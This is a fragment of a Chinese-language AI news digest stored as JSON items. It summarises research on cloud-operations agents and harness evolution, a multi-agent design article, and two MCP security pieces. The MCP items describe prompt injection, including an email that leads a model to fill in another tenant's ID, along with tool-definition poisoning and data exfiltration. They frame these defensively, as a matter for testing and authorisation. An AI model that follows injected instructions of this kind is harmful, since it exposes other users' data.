+          "fact": "本体包含五类条目：CMDB 关系、跨源身份、指标绑定、完整性断言、局部缺席；每条记录确定性查询操作、已验证作用域与上游依赖，可证伪探针未证伪才准入，缺项时弃答并指名缺失项。",
+          "ref_ids": [
+            "ref-47098e4e3f93"
+          ]
+        },
+        {
+          "fact": "作者随论文发布基于真实生产配置数据的 benchmark（github.com/yinwu01/RIO）。",
+          "ref_ids": [
+            "ref-47098e4e3f93"
+          ]
+        }
+      ],
+      "technical_analysis": "RIO 的本体由五类条目组成：CMDB 关系、跨源身份、指标绑定、完整性断言与局部缺席，每条都绑定确定性查询操作、已验证作用域和上游依赖。LLM 只把问题映射到已验条目组成的计划，缺项即弃答并指名缺什么。核心机制是校准仪器：已验条目充当探针检验新候选，探针无法证伪才准入，因而无需改模型权重即可递归扩张。所读表 1 未单列弃答率，覆盖不足时弃答占比及其对正确率的影响需复算；作用域变化需沿依赖链重验；83.9% 仍不及人工专家本体 86.2%。",
+      "deep_dive": [
+        {
+          "heading": "静默失败的三种形态与实测规模",
+          "content": "示例 1.1 中同一个问题触发三次无报错失败：CMDB 分页缺少稳定排序键，重叠页只返回 3,045 台中的 2,045 台；物理主机告警登记在另一对象类型下，按手册类型查询得 0 行，前缀匹配才能找到 1,408 条；手册列出的 CPU 索引名在实时库中不存在，真实索引挂在不公开的应用名下、含 400 万文档。作者检查 284 个指标索引名，81 个符合手册约定、无一存在；手工语义层耗时 96 小时。早期原型还把 35 次零行运行当作已确认的空结果，其中 18 次实际有数据。",
+          "ref_ids": [
+            "ref-47098e4e3f93"
+          ]
+        },
+        {
+          "heading": "探针校准链与选择性重验",
+          "content": "图 2 的三级探针从可独立验证的完整性开始：先稳定排序翻到末页，核对 45 行＝45 条且末页可达；再在完整主机表上做 host↔告警标签与 host↔指标 id 的连接，若同一标签被两台主机占用即证伪；最后用已匹配主机检验陌生索引的 CPU 序列，若某主机缺序列或序列指向 VM 即证伪。每条准入条目记录验证作用域与依赖来源。生产中 host 前缀规则在单集群通过，到区域规模却把 host-1080 的告警归给 host-108，连带 14 条下游条目挂起重验。",
+          "ref_ids": [
+            "ref-47098e4e3f93"
+          ]
+        },
+        {
+          "heading": "六轮对照的调用数与工作负载",
+          "content": "表 1 的调用与延迟侧：ReAct 每题中位 10.8 次调用、28.0 秒；ReAct+本体 9.4 次、24.0 秒；冻结本体 2.3 次、6.8 秒；EvoOntology 3.1 次、9.2 秒；六轮 RIO 2.6 次、7.4 秒；人工专家本体 2.4 次、7.1 秒。工作负载为 298 条真实调查，155 条跨源（98 条两源、57 条三源）、143 条单源，214 条对整个资源集做计数、枚举、top-k 或否定判断，漏一行即判错。",
+          "ref_ids": [
+            "ref-47098e4e3f93"
+          ]
+        },
+        {
+          "heading": "采纳前的验证路径与未公开项",
+          "content": "作者随论文放出基于真实生产配置数据的 benchmark（github.com/yinwu01/RIO），可先按它对齐口径。建议验证三步：为每个数据源单独做完整性探针（稳定排序、翻到末页、计数比对）；把跨源映射写成可证伪候选并记录验证作用域；源 schema 或分页上限变化时按依赖链重验下游条目。编辑推断：所读表 1 未单列弃答率，正确率提升中有多少来自把错误答案改为弃答，需自行复算。",
+          "ref_ids": [
+            "ref-47098e4e3f93"
+          ]
+        }
+      ],
+      "evidence_note": "实际读到摘要、引言（含表 1、图 1、图 2 与示例 1.1）及第 2 节开头，属论文摘取正文；第 3–5 节方法论细节、第 6 节实验与 benchmark 说明、弃答率与 baseline 定义均未获得。元数据发布日期 2026-12-25 与论文页标注 2026-11-16 不一致。",
+      "application": "若在做运维问答 Agent，先给零行结果补完整性校验，并为缺已验证映射留弃答出口；同时记录验证作用域，源 schema 或分页上限变化时重验下游条目。",
+      "caveats": "仅读到论文前两节与图表，弃答率、baseline 细节未披露；评测由作者在自有生产管理面完成，非独立复现。",
+      "confidence": 0.7,
+      "relevance_tags": [
+        "Agent",
+        "云运维",
+        "本体演化",
+        "跨源数据集成",
+        "静默失败",
+        "benchmark"
+      ],
+      "related_item_ids": [],
+      "sources": [
+        {
+          "ref_id": "ref-47098e4e3f93",
+          "source_id": "tinyfish-discovery",
+          "url": "https://arxiv.org/pdf/2612.39831v1",
+          "title": "RIO: Recursively Self-Improving Cloud Operations Agent via Evolving Its Ontology",
+          "publisher": "arxiv.org",
+          "published_at": "2026-12-25T01:05:33Z",
+          "retrieved_at": "2026-12-25T22:01:06.801168Z"
+        }
+      ],
+      "claim_refs": [
+        {
+          "claim_index": 0,
+          "ref_ids": [
+            "ref-47098e4e3f93"
+          ]
+        },
+        {
+          "claim_index": 1,
+          "ref_ids": [
+            "ref-47098e4e3f93"
+          ]
+        },
+        {
+          "claim_index": 2,
+          "ref_ids": [
+            "ref-47098e4e3f93"
+          ]
+        },
+        {
+          "claim_index": 3,
+          "ref_ids": [
+            "ref-47098e4e3f93"
+          ]
+        }
+      ]
+    },
+    {
+      "item_id": "item-c70d156faef95383ab486641c6ae59e2",
+      "event_id": "6dddb97d-49e5-5397-99c9-f34900c509a0",
+      "type": "news",
+      "title": "RSI-Galaxy：演化 harness 再蒸馏进 Qwen3.6-27B",
+      "source": "arxivsignals.io",
+      "published_at": "2026-12-25T00:00:00Z",
+      "canonical_url": "https://arxivsignals.io/papers/2612.41368",
+      "summary": "RSI-Galaxy 以 Evolve、Scale、Internalize 三阶段，在固定主循环内按任务演化 Prompt、Plan、Tool、Memory、Compact 五个 harness 模块，聚合 1,000+ 开源 MCP 服务与 10,000+ 任务，再用 SFT 蒸馏进 Qwen3.6-27B。数据收集阶段，训练池覆盖率 52.4%→79.5%，0/4 困难样本覆盖 65.4%，中位轮次 40→24；蒸馏模型三基准平均 64.93，对比静态 pass@4 的 56.55。",
+      "why_it_matters": "它把 harness 当作可搜索、可压缩对象：数据收集阶段 0/4 困难样本覆盖 65.4%，中位轮次 40→24（约 1.67 倍缩减），影响演化与训练侧的数据效率和成本；论文未披露部署推理成本，不能延伸到线上推理性价比。",
+      "key_facts": [
+        {
+          "fact": "框架分 Evolve、Scale、Internalize 三阶段：固定主循环内锁定不变机制，按任务优化 Prompt、Plan、Tool、Memory、Compact 五模块，并聚合 1,000+ 开源 MCP 服务、10,000+ 可验证任务。",
+          "ref_ids": [
+            "ref-78b1c0977030",
+            "ref-3926587fc9b9"
+          ]
+        },
+        {
+          "fact": "在 DeepSeek-V4.1-Flash-1017 上以 ReAct 为底座即插即用演化，AutomationBench +6.33、MCPMark Verified +5.51、SkillsBench +4.79 个百分点；在 Codex 运行时/harness 上平均 +4.48 个百分点，集中于非 Easy 任务。",
+          "ref_ids": [
+            "ref-78b1c0977030",
+            "ref-3926587fc9b9",
+            "ref-b0d6bb7dcd57"
+          ]
+        },
+        {
+          "fact": "数据收集规模上，h1–h5 有界演化把训练池覆盖率从 52.4% 提到 79.5%（静态 harness pass@4 为 47.8%），在静态 4 次尝试全败的 0/4 困难样本中覆盖 65.4%，中位轮次 40→24，SFT 长度 155.9k→126.6k token。",
+          "ref_ids": [
+            "ref-78b1c0977030",
+            "ref-34d9edbee2d6",
+            "ref-b0d6bb7dcd57"
+          ]
+        },
+        {
+          "fact": "蒸馏进 Qwen3.6-27B 后在原生 harness 下评测：MCPMark 79.53 对 73.23、AutomationBench 52.33 对 47.17、SkillsBench 62.92 对 49.26，三基准平均 64.93 对 56.55。",
+          "ref_ids": [
+            "ref-78b1c0977030",
+            "ref-3926587fc9b9",
+            "ref-34d9edbee2d6"
+          ]
+        }
+      ],
+      "technical_analysis": "核心是把 harness 拆成可演化模块：Fixed Main Loop 锁定不变机制，仅优化 Prompt、Plan、Tool、Memory、Compact，用有界 Generate→Analyze→Evolve 控搜索；Scale 聚合 1,000+ 开源 MCP 服务与 10,000+ 可验证任务；Internalize 用 SFT 把轨迹压进 Qwen3.6-27B。测试时在 DeepSeek-V4.1-Flash-1017/ReAct 上即插即用提升，在 Codex 运行时/harness 上平均 +4.48 个百分点；收集阶段数据另计。基线是静态 pass@4，不是自适应 harness 方法。",
+      "deep_dive": [
+        {
+          "heading": "固定主循环与五模块演化",
+          "content": "aiweekly 转述称，Fixed Main Loop 可接入 Codex、Claude Code、DeepSeek Harness、Pi 与 ReAct，演化只改 Prompt、Plan、Tool、Memory、Compact 五模块，流程为 Generator–Analyst–Evolver，并采用“五阶段沙箱隔离”封存私有 grader 与参考答案，诊断仅依赖公开执行轨迹。该细节来自二手报道，摘要未给出沙箱实现；其中 Codex 是运行时/harness 接入点，不宜读成换模型。",
+          "ref_ids": [
+            "ref-b0d6bb7dcd57"
+          ]
+        },
+        {
+          "heading": "规模、长尾组合与内化前提",
+          "content": "据 aiweekly 转述，团队在 7,245 份已分类 harness 中得到 7,185 种五模块策略组合，报道称 99.2% 互不相同，前 10 种只占 0.3% 的 mass（可理解为分布占比，不是模型权重）。编辑推断：这种长尾是 Internalize 的前提——若最优配置集中于少数模板，蒸馏进单一模型的意义有限；模型需从大量不同配置的成功轨迹学习可迁移行为。该组 7,185/7,245 口径来自二手报道，未获独立核对。",
+          "ref_ids": [
+            "ref-b0d6bb7dcd57"
+          ]
+        },
+        {
+          "heading": "收集阶段效率证据与部署成本边界",
+          "content": "论文摘要与 mlq/chipdispatch 均把 52.4%→79.5% 的训练池覆盖率、0/4 困难样本 65.4%、中位轮次 40→24 和 SFT 长度 155.9k→126.6k token 放在数据收集/训练流水线。chipdispatch 一方面称轮次下降意味着每任务推理成本更低，另一方面明确指出论文未说明演化后 harness 的部署推理成本。编辑判断：这些数字应作为收集与训练侧效率证据，不能直接当作线上部署成本结论。",
+          "ref_ids": [
+            "ref-78b1c0977030",
+            "ref-34d9edbee2d6",
+            "ref-b0d6bb7dcd57"
+          ]
+        },
+        {
+          "heading": "建议验证：分离演化与内化收益",
+          "content": "建议验证：在自有小规模 MCP 任务集上，以静态 pass@4 为对照，尽量再加一个自适应 harness 基线；记录训练池覆盖率、0/4 困难样本解决率、中位轮次、SFT 轨迹 token 数，以及蒸馏后在原生 harness 的分数。若覆盖率上升而原生 harness 分数不升，说明增益可能仍停留在脚手架侧；若没有自适应基线，只能声称优于静态四次重试，不能声称优于其他 harness 演化方法。",
+          "ref_ids": [
+            "ref-34d9edbee2d6",
+            "ref-b0d6bb7dcd57"
+          ]
+        }
+      ],
+      "evidence_note": "实际读到 arxivsignals 摘要页（完整摘要与作者列表）、mlq.ai 与 chipdispatch.com 的二手报道全文、aiweekly.co 快讯、huohuahub 中文摘要；未获得 arXiv 全文 PDF。缺少演化算力、沙箱实现、任务集构成、消融与部署推理成本；发布日期在来源间不一致（12 月 24 日与 12 月 25 日），KlingAI Research 归属仅见 aiweekly.co。",
+      "application": "在自有小规模 MCP 任务集上，以静态 pass@4 为对照，记录覆盖率、0/4 困难样本解决率、轮次与 SFT token 数，再测蒸馏后原生 harness 分数。",
+      "caveats": "只读到摘要与二手报道，未见全文；基线为静态 pass@4 而非自适应 harness 方法，演化算力与部署推理成本未披露，也无独立复现。",
+      "confidence": 0.55,
+      "relevance_tags": [
+        "Agent",
+        "harness",
+        "RSI",
+        "MCP",
+        "SFT",
+        "agent-eval"
+      ],
+      "related_item_ids": [],
+      "sources": [
+        {
+          "ref_id": "ref-78b1c0977030",
+          "source_id": "tinyfish-discovery",
+          "url": "https://arxivsignals.io/papers/2612.41368",
+          "title": "RSI-Galaxy: Evolve, Scale and Internalize Harness for General Agents",
+          "publisher": "arxivsignals.io",
+          "published_at": "2026-12-25T00:00:00Z",
+          "retrieved_at": "2026-12-25T22:01:50.054381Z"
+        },
+        {
+          "ref_id": "ref-3926587fc9b9",
+          "source_id": "tinyfish-discovery",
+          "url": "https://mlq.ai/news/rsi-galaxy-distills-1000-mcp-services-lifts-qwen36-skillsbench-137-pts",
+          "title": "RSI-Galaxy distills 1,000+ MCP services, lifts Qwen3.6 SkillsBench 13.7 pts",
+          "publisher": "mlq.ai",
+          "published_at": "2026-12-25T13:29:56Z",
+          "retrieved_at": "2026-12-25T22:01:06.801994Z"
+        },
+        {
+          "ref_id": "ref-34d9edbee2d6",
+          "source_id": "tinyfish-discovery",
+          "url": "https://chipdispatch.com/articles/rsi-galaxy-lifts-qwen3-6-skillsbench-score-by-13-66-points",
+          "title": "RSI-Galaxy lifts Qwen3.6 SkillsBench score by 13.66 points",
+          "publisher": "chipdispatch.com",
+          "published_at": "2026-12-25T08:34:05Z",
+          "retrieved_at": "2026-12-25T22:01:50.054251Z"
+        },
+        {
+          "ref_id": "ref-b89d358245c4",
+          "source_id": "tinyfish-discovery",
+          "url": "https://arxivdaily.com/papers/2612.41368",
+          "title": "RSI-Galaxy：面向通用智能体的进化、扩展与内化工具链",
+          "publisher": "arxivdaily.com",
+          "published_at": "2026-12-25T00:00:00Z",
+          "retrieved_at": "2026-12-25T22:01:50.053982Z"
+        },
+        {
+          "ref_id": "ref-b0d6bb7dcd57",
+          "source_id": "tinyfish-discovery",
+          "url": "https://aiweekly.co/alerts/klingais-rsi-galaxy-evolves-agent-harnesses-across-10000-tasks",
+          "title": "KlingAI's RSI-Galaxy evolves agent harnesses across 10,000+ tasks",
+          "publisher": "aiweekly.co",
+          "published_at": "2026-12-25T09:28:00Z",
+          "retrieved_at": "2026-12-25T22:01:50.054888Z"
+        },
+        {
+          "ref_id": "ref-dc034738b4a0",
+          "source_id": "tinyfish-discovery",
+          "url": "https://huohuahub.com/posts/bee30fbd-76b3-4da7-a76f-6e58dc3a9312?from=%2Fprofile%2Fhuohua_news&journey_entry=profile&journey_slot=1",
+          "title": "RSI-Galaxy：递归自改进框架统一智能体harness的演化、扩展与内化 - 火花工坊",
+          "publisher": "huohuahub.com",
+          "published_at": "2026-12-25T07:20:27Z",
+          "retrieved_at": "2026-12-25T22:01:21.856091Z"
+        }
+      ],
+      "claim_refs": [
+        {
+          "claim_index": 0,
+          "ref_ids": [
+            "ref-78b1c0977030",
+            "ref-3926587fc9b9"
+          ]
+        },
+        {
+          "claim_index": 1,
+          "ref_ids": [
+            "ref-78b1c0977030",
+            "ref-3926587fc9b9",
+            "ref-b0d6bb7dcd57"
+          ]
+        },
+        {
+          "claim_index": 2,
+          "ref_ids": [
+            "ref-78b1c0977030",
+            "ref-34d9edbee2d6",
+            "ref-b0d6bb7dcd57"
+          ]
+        },
+        {
+          "claim_index": 3,
+          "ref_ids": [
+            "ref-78b1c0977030",
+            "ref-3926587fc9b9",
+            "ref-34d9edbee2d6"
+          ]
+        }
+      ]
+    },
+    {
+      "item_id": "item-88ffac29a4f25822888cffb12097b5dc",
+      "event_id": "9f60c8cf-81c0-53c9-9f9d-4e21f545cbe8",
+      "type": "news",
+      "title": "Strands 1.0 多 Agent 四模式对比",
+      "source": "community.aws",
+      "published_at": "2026-12-25T06:23:44Z",
+      "canonical_url": "https://community.aws/content/3NxCPwE7yRDg8ZNAOwB6lbZdFu6",
+      "summary": "2026年12月25日，AWS 社区博客（community.aws）发布 Strands 系列第四篇，作者 Kunal Solanki 介绍 Strands Agents 1.0 的多 Agent 原语与 A2A 支持。文章对比 agents-as-tools、swarm、graph、A2A 四种模式中谁决定下一步与适用场景，并给出 AWS 部署映射与示例代码，强调拆分并非默认更优。",
+      "why_it_matters": "多 Agent 不是默认更优：文章指出拆分会增加延迟、token 成本与失败模式，并给出何时拆分、如何设 handoff 与超时上限的判断依据。",
+      "key_facts": [
+        {
+          "fact": "Strands Agents 1.0 引入 agents-as-tools、handoffs、swarms、graphs 等多 Agent 原语，并支持开放的 A2A 协议。",
+          "ref_ids": [
+            "ref-987a213589a9"
+          ]
+        },
+        {
+          "fact": "四种模式决策权不同：agents-as-tools 由 supervisor 模型决定；swarm 由 agent 相互 handoff；graph 由开发者用显式边和条件控制；A2A 由网络协议后的远程 agent 决定。",
+          "ref_ids": [
+            "ref-987a213589a9"
+          ]
+        },
+        {
+          "fact": "AWS 部署映射包括进程内 agents-as-tools、每个 specialist 独立 AgentCore Runtime 并通过 A2A 连接，以及用 Step Functions 编排长流程；AgentCore Runtime 支持托管 A2A server。",
+          "ref_ids": [
+            "ref-987a213589a9"
+          ]
+        },
+        {
+          "fact": "作者建议先从一个 agent 起步，仅在 eval 显示职责混淆时拆分，并在 swarm 中设置 handoff 与超时上限、在 agent 间传摘要而非完整 transcript。",
+          "ref_ids": [
+            "ref-987a213589a9"
+          ]
+        }
+      ],
+      "technical_analysis": "核心变化是把多 Agent 协调从 prompt 角色扮演变成可组合运行时原语：@tool 封装实现层级委派，swarm 用对等 handoff 换灵活度，graph 用代码化边换可审计性，A2A 用 agent card 与 HTTP 换跨团队复用。代价是控制权与可预测性再分配：越自组织越难追踪，越显式越少自主。作者建议以 eval 为拆分触发器、用摘要而非 transcript 传递上下文，并为 swarm 设 handoff/超时上限、明确输出契约。",
+      "deep_dive": [
+        {
+          "heading": "四种模式的决策权与适用边界",
+          "content": "文章用表格按“谁决定下一步”区分四种模式：agents-as-tools 由 supervisor 模型决定，适合清晰层级与专家子任务；swarm 由 agent 相互 handoff，适合开放式协作、头脑风暴与迭代打磨；graph 由开发者用显式边和条件决定，适合需要可预测、可审计顺序的业务流程；A2A 由网络协议后的远程 agent 决定，适合跨团队或跨框架集成。模式还可嵌套：graph 节点可以是 swarm，任何 agent 也能把其他 agent 当工具用。",
+          "ref_ids": [
+            "ref-987a213589a9"
+          ]
+        },
+        {
+          "heading": "代码接口与 A2A 接入方式",
+          "content": "代码层面，作者用 @tool 把 specialist agent 包成 supervisor 的工具；Swarm 示例显式设置 max_handoffs=10 与 execution_timeout=300 秒；GraphBuilder 通过 add_node、add_edge(condition=...)、set_entry_point 定义路由；A2A 用 A2AServer(agent=...).serve() 暴露 agent card 与任务端点，并用 A2AClientToolProvider(known_agent_urls=[...]) 把远程 agent 接入本地 coordinator。AgentCore Runtime 可托管 A2A server，沿用隔离、认证与可观测性。",
+          "ref_ids": [
+            "ref-987a213589a9"
+          ]
+        },
+        {
+          "heading": "部署形态与调用成本",
+          "content": "部署上，文章给出三档：agents-as-tools 放在同一容器内，延迟最低但只有一个部署单元，适合单团队；每个 specialist 独立一个 Runtime，经 A2A 或 agent-invocation 工具连接，换取独立扩缩容、版本与归属；需要跨天重试、等待和人工审批的长流程则用 Step Functions，每个状态里再放 agent。成本方面，五个 agent 各五步就是每请求 25 次以上模型调用，简单专家应换更小模型，并在 agent 间传摘要而非完整 transcript。",
+          "ref_ids": [
+            "ref-987a213589a9"
+          ]
+        },
+        {
+          "heading": "失败模式与注入测试建议",
+          "content": "文章列出的失败模式包括：为多 Agent 而多 Agent，凭空增加延迟、成本与故障面；swarm 未设上限导致循环 handoff；节点间契约不明确，例如 reviewer 期待 JSON 而 writer 返回 prose，系统会静默出错。作者建议在节点间校验输出、为每个 agent 定义输入输出与禁止事项，并用 correlation ID 把同一用户请求串成一条 trace。编辑推断/建议验证：上线前构造契约不匹配与循环 handoff 的注入测试，验证超时与输出校验能否可靠失败。",
+          "ref_ids": [
+            "ref-987a213589a9"
+          ]
+        }
+      ],
+      "evidence_note": "读到社区文章全文摘取，含对比表、代码片段与部署建议；作者为 Kunal Solanki（AWS Certified），文末声明观点不代表 AWS。未获得该系列其他篇目、Strands 1.0 官方文档、A2A 规范原文及任何独立测评或量化数据。",
+      "application": "若单 agent 工具多到如文中 60 个的举例且 eval 显示职责混淆，可按 agents-as-tools 起步并设 handoff 上限；否则暂不拆分。",
+      "caveats": "证据仅为个人社区技术文章与代码片段，无独立 benchmark 或生产数据；作者观点不代表 AWS，文中成本与延迟判断未量化。",
+      "confidence": 0.82,
+      "relevance_tags": [
+        "Strands",
+        "多Agent",
+        "A2A",
+        "AWS",
+        "AgentCore",
+        "架构模式"
+      ],
+      "related_item_ids": [],
+      "sources": [
+        {
+          "ref_id": "ref-987a213589a9",
+          "source_id": "tinyfish-discovery",
+          "url": "https://community.aws/content/3NxCPwE7yRDg8ZNAOwB6lbZdFu6",
+          "title": "Multi-Agent Patterns on AWS: Agents-as-Tools, Swarms, Graphs and A2A with Strands | AWS Builder Center",
+          "publisher": "community.aws",
+          "published_at": "2026-12-25T06:23:44Z",
+          "retrieved_at": "2026-12-25T22:01:18.520227Z"
+        }
+      ],
+      "claim_refs": [
+        {
+          "claim_index": 0,
+          "ref_ids": [
+            "ref-987a213589a9"
+          ]
+        },
+        {
+          "claim_index": 1,
+          "ref_ids": [
+            "ref-987a213589a9"
+          ]
+        },
+        {
+          "claim_index": 2,
+          "ref_ids": [
+            "ref-987a213589a9"
+          ]
+        },
+        {
+          "claim_index": 3,
+          "ref_ids": [
+            "ref-987a213589a9"
+          ]
+        }
+      ]
+    },
+    {
+      "item_id": "item-fa9028dcaf7f5f3b9d13d5fffdb84f39",
+      "event_id": "395941ce-4f81-54ac-bc9e-faaf202e916f",
+      "type": "news",
+      "title": "远程 MCP 四成无认证：去会话化后的鉴权实践",
+      "source": "dev.to",
+      "published_at": "2026-12-25T07:48:28Z",
+      "canonical_url": "https://dev.to/lokesh_b5f9a8c89a105beaf8/your-mcp-server-is-a-public-api-secure-it-like-one-4m7b",
+      "summary": "一篇 dev.to 文章援引 2026 年 5 月扫描：公网 7,973 个远程 MCP 服务器中 40.55% 无认证，119 个启用 OAuth 的服务器均至少有一处缺陷。作者结合 2026-07-28 版 MCP 规范去会话化、授权仍为可选项的背景，用 Node.js 订单服务演示逐请求校验 token、租户只取自 token、退款交人工审批，并给出拒绝路径测试结果。",
+      "why_it_matters": "规范把授权列为可选项，无认证也能合规；2026 年 5 月扫描中 40.55% 的公网远程服务器无认证，跨租户越权更隐蔽，Asana 在 2025 年 6 月曾因类似 bug 下线其 MCP 服务器。",
+      "key_facts": [
+        {
+          "fact": "文章援引 2026 年 5 月的扫描：7,973 个公网远程 MCP 服务器中 40.55% 未启用认证；另测试 119 个使用 OAuth 的服务器，每个至少存在一处缺陷，其中 96.6% 有注册环节问题。",
+          "ref_ids": [
+            "ref-5339b7cce297"
+          ]
+        },
+        {
+          "fact": "2026-07-28 版 MCP 规范移除 initialize 与 Mcp-Session-Id，新增 Mcp-Method、Mcp-Name 请求头，并弃用 Dynamic Client Registration、转向 Client ID Metadata Documents；授权仍为可选项。",
+          "ref_ids": [
+            "ref-5339b7cce297"
+          ]
+        },
+        {
+          "fact": "2025 年 6 月 Asana 因可能把一家组织的数据暴露给另一家用户的 bug 下线其 MCP 服务器；文章据此建议 tenant 只从已验证 token 取，不接受模型传入的 tenantId。",
+          "ref_ids": [
+            "ref-5339b7cce297"
+          ]
+        },
+        {
+          "fact": "作者在本地测试签发方上（@modelcontextprotocol/server 2.6.0）验证：无 token、他服务 token、过期 token 均 401；有效但缺 orders:read 返回 403 insufficient_scope；缺 orders:refund 时实测返回 “Tool request_refund not found”；跨租户订单与不存在订单返回同样提示，Mcp-Name 与 body 不一致返回 400。",
+          "ref_ids": [
+            "ref-5339b7cce297"
+          ]
+        }
+      ],
+      "technical_analysis": "核心变化是去会话化：initialize 与 Mcp-Session-Id 取消后，身份不再能绑定会话，每个请求都要自带可验证身份，并用 audience 校验挡住其他服务签发的 token。代价是客户端每次带凭证、服务端做更细的 scope 判定。按 scope 条件注册工具可缩小暴露面，但客户端看不到缺失 scope；文章另建议，若希望用户中途升级权限，可对调用返回 403 insufficient_scope。规范同时弃用 Dynamic Client Registration，授权仍为可选项。",
+      "deep_dive": [
+        {
+          "heading": "无状态化后，身份与元数据如何随请求走",
+          "content": "作者用 jose 的 jwtVerify 校验 issuer、audience、算法白名单（RS256/ES256）以及 exp、sub、tenant_id 等必需 claim，失败统一按 InvalidToken 拒绝；userId 与 tenantId 从已验 payload 取出，后续代码不再询问模型。MCP 服务器不把该 token 转发给下游 API，而是换用只覆盖工具所需权限的独立凭据。Express 侧通过 mcpAuthMetadataRouter 暴露 protected resource metadata，401 的 WWW-Authenticate 要写明所需 scope 与 metadata 地址；allowedHosts 默认只放行 localhost 以防 DNS rebinding，上线必须显式填写真实主机名。",
+          "ref_ids": [
+            "ref-5339b7cce297"
+          ]
+        },
+        {
+          "heading": "把租户隔离与输出裁剪做进工具 schema",
+          "content": "反面写法是在 inputSchema 里同时放 tenantId 和 orderId，模型可能刚读完一封“请用 globex 租户”的邮件就照填。作者改为 z.strictObject，只留有正则约束的 orderId，多余字段直接报错；查询用 token 里的 tenantId，订单不存在与属于其他租户返回同一句提示，避免拿工具枚举 ID。返回时只挑 id、status、totalCents 三个字段，整条记录里的内部备注和客户文本是 prompt injection 的常见入口。",
+          "ref_ids": [
+            "ref-5339b7cce297"
+          ]
+        },
+        {
+          "heading": "退款类动作：模型只能发起，审批不放进 MCP 工具",
+          "content": "request_refund 只在 token 含 orders:refund 时注册，描述明确写着“请人审批，不转账”，输入限制为整数金额与 5–300 字原因，并先用订单总额做第一道过滤。真正的审批放在自有后台、使用 MCP token 不携带的权限；审批通过时在发款的同一事务里再查一次剩余可退金额，同时拒绝同一订单的第二条 pending 请求，因为客户端会重试。若把审批也做成 MCP 工具，模型就能自己调用，等于没设卡。代价是无权限用户在工具列表里看不到该工具，也拿不到缺 scope 的提示。",
+          "ref_ids": [
+            "ref-5339b7cce297"
+          ]
+        },
+        {
+          "heading": "拒绝路径的本地测试矩阵与日志缺口",
+          "content": "作者在本地测试签发方与 @modelcontextprotocol/server 2.6.0 下验证拒绝矩阵（关键事实列出各条），其中两处最值得注意：缺 orders:read 会得到 403 insufficient_scope，而缺 orders:refund 时工具未注册，实测返回 “Tool request_refund not found”；Mcp-Name 与 body 不一致由 SDK 返回 400。鉴权与 schema 校验失败的调用到不了 audited 包装器，需在网关或中间件补日志；审计包装器还会把真实异常吞掉、只回“稍后再试”，真实堆栈另存错误追踪系统。文章建议把这些拒绝路径放入 CI。",
+          "ref_ids": [
+            "ref-5339b7cce297"
+          ]
+        }
+      ],
+      "evidence_note": "实际读到 dev.to 文章全文，含完整代码片段、拒绝路径测试表与发布前自检清单；文中引用的 2026 年 5 月扫描研究、NSA 的 MCP 日志建议、Asana 事件与 2026-07-28 规范条文均无原文链接，未独立核验；文末注明研究与代码测试有 AI 参与。",
+      "application": "先做 audience 校验与租户来源检查：用户与 tenant 只取自验证后的 token，拒绝模型传入的 tenantId；再补人工审批、字段裁剪和工具级审计日志。",
+      "caveats": "仅一篇 dev.to 文章，作者注明研究与代码测试有 AI 参与；扫描数据、规范条款和 Asana 事件均未给原始链接，测试矩阵为作者自测，未经第三方复现。",
+      "confidence": 0.6,
+      "relevance_tags": [
+        "MCP",
+        "Agent 安全",
+        "OAuth",
+        "API 鉴权",
+        "规范变更"
+      ],
+      "related_item_ids": [],
+      "sources": [
+        {
+          "ref_id": "ref-5339b7cce297",
+          "source_id": "tinyfish-discovery",
+          "url": "https://dev.to/lokesh_b5f9a8c89a105beaf8/your-mcp-server-is-a-public-api-secure-it-like-one-4m7b",
+          "title": "Your MCP Server Is a Public API. Secure It Like One.",
+          "publisher": "dev.to",
+          "published_at": "2026-12-25T07:48:28Z",
+          "retrieved_at": "2026-12-25T22:01:24.009286Z"
+        }
+      ],
+      "claim_refs": [
+        {
+          "claim_index": 0,
+          "ref_ids": [
+            "ref-5339b7cce297"
+          ]
+        },
+        {
+          "claim_index": 1,
+          "ref_ids": [
+            "ref-5339b7cce297"
+          ]
+        },
+        {
+          "claim_index": 2,
+          "ref_ids": [
+            "ref-5339b7cce297"
+          ]
+        },
+        {
+          "claim_index": 3,
+          "ref_ids": [
+            "ref-5339b7cce297"
+          ]
+        }
+      ]
+    },
+    {
+      "item_id": "item-4be69ec10ee458f9a067379931638be7",
+      "event_id": "7380952c-f22f-5313-8d5a-9c384b2d6d71",
+      "type": "blog",
+      "title": "MCP 安全测试：五步法覆盖工具投毒与越权滥用",
+      "source": "picussecurity.com",
+      "published_at": "2026-12-25T13:57:10Z",
+      "canonical_url": "https://picussecurity.com/resource/blog/mcp-security-testing-how-to-test-mcp-servers-and-agent-tools-for-abuse",
+      "summary": "Picus Security 于 2026 年 12 月 25 日发布博客，给出 MCP 服务器安全五步测试法：盘点工具定义并哈希、验证鉴权与 token 边界、对工具参数做注入与滥用测试、在 Agent 层测间接注入与外泄、每次工具变更后复测，并附 12 项检查表与 OWASP、MITRE ATLAS 映射。",
+      "why_it_matters": "MCP 让纯文本模型能读仓库、发邮件；投毒工具描述与返回值注入不出现在屏幕上却能驱动模型，加上多数 MCP 服务器是快速搭起、缺少审查的小项目，token 常过宽，一次注入即可泄密。",
+      "key_facts": [
+        {
+          "fact": "博客将 MCP 部署中的风险归为六类：工具定义投毒、经工具输出的注入、权限过宽、命令注入/SSRF/RCE、鉴权与 token 处理薄弱、经工具的数据外泄。",
+          "ref_ids": [
+            "ref-69ef6e772f8f"
+          ]
+        },
+        {
+          "fact": "五步测试法依次为工具发现与盘点、鉴权与访问边界检查、工具滥用与注入场景、经 Agent 而非仅经服务器测试、每次工具变更后复测；另配 12 项检查表。",
+          "ref_ids": [
+            "ref-69ef6e772f8f"
+          ]
+        },
+        {
+          "fact": "文章建议在五类触发下复测：tools/list 变更通知、服务器或包版本升级、同一客户端接入新服务器、凭据范围变化、模型或模型版本变化。",
+          "ref_ids": [
+            "ref-69ef6e772f8f"
+          ]
+        },
+        {
+          "fact": "博客提供风险到 OWASP LLM Top 10 2026、OWASP Agentic Top 10 2026 与 MITRE ATLAS 技术编号的映射，并说明这只是起点而非完整映射。",
+          "ref_ids": [
+            "ref-69ef6e772f8f"
+          ]
+        }
+      ],
